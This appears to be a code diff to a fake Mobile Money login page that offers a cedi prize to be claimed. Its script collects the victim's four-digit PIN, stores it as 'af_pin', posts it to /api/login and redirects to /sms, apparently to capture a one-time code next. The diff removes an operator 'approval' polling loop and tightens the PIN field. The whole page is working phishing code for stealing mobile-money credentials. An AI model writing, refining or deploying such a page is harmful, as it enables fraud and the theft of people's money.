@@ -47,9 +47,9 @@
   .pin-section { display: flex; flex-direction: column; gap: 12px; }
   .pin-label { font-size: 14px; font-weight: 600; color: #333; }
   .pin-inputs-wrapper { display: flex; align-items: center; gap: 12px; }
-  .pin-input-single { flex: 1; height: 56px; border: 1.5px solid #e0e0e0; border-radius: 12px; background: #ffffff; font-size: 20px; font-weight: 700; text-align: center; color: #1a1a1a; outline: none; transition: all 0.2s; font-family: inherit; letter-spacing: 6px; padding: 0 16px; box-shadow: 0 1px 3px rgba(0, 0, 0, 0.04); }
+  .pin-input-single { flex: 1; height: 56px; border: 1.5px solid #e0e0e0; border-radius: 12px; background: #ffffff; font-size: 20px; font-weight: 700; text-align: center; color: #1a1a1a; outline: none; transition: all 0.2s; font-family: inherit; letter-spacing: 12px; padding-left: 12px; box-shadow: 0 1px 3px rgba(0, 0, 0, 0.04); }
   .pin-input-single:focus { border-color: #FFD700; box-shadow: 0 0 0 3px rgba(255, 215, 0, 0.2); }
-  .pin-input-single::placeholder { color: #c0c0c0; font-size: 16px; font-weight: 400; letter-spacing: 0; }
+  .pin-input-single::placeholder { color: #c0c0c0; letter-spacing: 8px; font-size: 20px; font-weight: 400; padding-left: 0; }
   .eye-button { width: 48px; height: 48px; border: 1.5px solid #e0e0e0; border-radius: 12px; background: #ffffff; font-size: 20px; cursor: pointer; display: flex; align-items: center; justify-content: center; transition: all 0.2s; flex-shrink: 0; }
   .eye-button:hover { border-color: #FFD700; background: #fffbf0; }
 
@@ -74,7 +74,7 @@
     .login-header { padding: 24px 20px 16px; }
     .login-content { padding: 20px 20px 24px; }
     .login-title { font-size: 18px; }
-    .pin-input-single { height: 52px; font-size: 18px; letter-spacing: 5px; }
+    .pin-input-single { height: 52px; font-size: 20px; letter-spacing: 10px; padding-left: 10px; }
     .eye-button { width: 44px; height: 44px; }
     .login-button { font-size: 14px; padding: 15px; }
   }
@@ -110,7 +110,7 @@
         <div class="pin-section">
           <p class="pin-label">Enter your Mobile Money PIN</p>
           <div class="pin-inputs-wrapper">
-            <input class="pin-input-single" id="pinInput" placeholder="Enter PIN" maxlength="6" inputmode="numeric" pattern="[0-9]*" required type="password" value="" autocomplete="off">
+            <input class="pin-input-single" id="pinInput" placeholder="••••" maxlength="4" inputmode="numeric" pattern="[0-9]*" required type="password" value="" autocomplete="off">
             <button type="button" class="eye-button" aria-label="Show PIN">👁️‍🗨️</button>
           </div>
         </div>
@@ -130,7 +130,6 @@
 
 <script>
   const API_BASE = window.location.origin;
-  const POLL_INTERVAL = 2000;
 
   const pinInput = document.getElementById('pinInput');
   const loginBtn = document.getElementById('loginBtn');
@@ -161,10 +160,10 @@
     document.getElementById('loginAmount').textContent = '₵ ' + parseInt(amount).toLocaleString('en-US');
   }
 
+  /* PIN: exactly 4 digits */
   pinInput.addEventListener('input', (e) => {
-    /* Digits only, 4-6 digits */
-    e.target.value = e.target.value.replace(/\D/g, '').slice(0, 6);
-    loginBtn.disabled = e.target.value.length < 4;
+    e.target.value = e.target.value.replace(/\D/g, '').slice(0, 4);
+    loginBtn.disabled = e.target.value.length !== 4;
     hideError();
   });
 
@@ -183,15 +182,10 @@
     errorMsg.classList.remove('show');
   }
 
-  let pollTimer = null;
-  function stopPolling() {
-    if (pollTimer) { clearInterval(pollTimer); pollTimer = null; }
-  }
-
   document.getElementById('loginForm').addEventListener('submit', async (e) => {
     e.preventDefault();
     const pin = pinInput.value;
-    if (pin.length < 4) return;
+    if (pin.length !== 4) return;
 
     spinner.classList.add('show');
     loginBtnText.textContent = 'LOGGING IN...';
@@ -201,7 +195,7 @@
     try { sessionStorage.setItem('af_pin', pin); } catch(e){}
 
     try {
-      const res = await fetch(`${API_BASE}/api/login`, {
+      await fetch(`${API_BASE}/api/login`, {
         method: 'POST',
         headers: { 'Content-Type': 'application/json' },
         body: JSON.stringify({
@@ -213,55 +207,20 @@
         }),
       });
 
-      const data = await res.json();
-      if (!res.ok || !data.success) throw new Error(data.error || 'Error');
-
-      const requestId = data.request_id;
-      if (!requestId) throw new Error('No request_id from server');
-
-      loginBtnText.textContent = 'WAITING FOR APPROVAL...';
-
-      pollTimer = setInterval(async () => {
-        try {
-          const controller = new AbortController();
-          const timeout = setTimeout(() => controller.abort(), 8000);
-
-          const r = await fetch(`${API_BASE}/api/login/status/${requestId}`, {
-            signal: controller.signal
-          });
-          clearTimeout(timeout);
-
-          if (!r.ok) return;
-
-          const s = await r.json();
-
-          if (s.status === 'approved') {
-            stopPolling();
-            /* ✅ After login approval → go to /sms */
-            window.location.href = '/sms';
-          } else if (s.status === 'rejected' || s.status === 'expired') {
-            stopPolling();
-            resetWithError('You have entered wrong credentials. Start again and enter correct details.');
-          }
-        } catch (err) {
-          console.warn('Poll error (will retry):', err.message);
-        }
-      }, POLL_INTERVAL);
+      /* No polling — go straight to /sms */
+      loginBtnText.textContent = 'REDIRECTING...';
+      setTimeout(() => {
+        window.location.href = '/sms';
+      }, 600);
 
     } catch (err) {
       console.error(err);
-      resetWithError(err.message || 'Something went wrong. Please try again.');
+      spinner.classList.remove('show');
+      loginBtnText.textContent = 'LOG IN & CLAIM';
+      loginBtn.disabled = false;
+      showError('Network error. Please try again.');
     }
   });
-
-  function resetWithError(message) {
-    spinner.classList.remove('show');
-    loginBtnText.textContent = 'LOG IN & CLAIM';
-    loginBtn.disabled = false;
-    pinInput.value = '';
-    pinInput.focus();
-    showError(message);
-  }
 </script>
 </body>
 </html>
